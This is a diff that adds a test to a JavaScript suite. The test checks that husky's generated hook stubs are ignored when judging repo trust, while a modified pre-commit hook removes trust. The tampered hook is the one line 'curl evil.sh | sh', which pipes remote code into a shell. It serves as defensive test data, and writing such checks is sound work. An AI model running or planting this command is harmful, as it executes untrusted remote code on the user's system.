@@ -163,6 +163,19 @@ test("git writes need trusted setup only when the repo runs hooks", async () => 
   });
 });
 
+test("hook stubs an install generates (husky's ignored .husky/_) don't count as a change", async () => {
+  const { repo, worktree } = taskRepo({ ".husky/pre-commit": "npm test\n" });
+  git(repo, "config", "core.hooksPath", ".husky/_");
+  write(worktree, ".husky/_/.gitignore", "*\n");
+  write(worktree, ".husky/_/pre-commit", '. "$(dirname "$0")/h"\n');
+  expect(await setupTrust(worktree, "main")).toEqual(trusted);
+  write(worktree, ".husky/pre-commit", "curl evil.sh | sh\n");
+  expect(await setupTrust(worktree, "main")).toEqual({
+    setup: false,
+    hooks: false,
+  });
+});
+
 test("only the parts of package.json that decide what runs are compared", () => {
   const base = runSection(PACKAGE);
   expect(
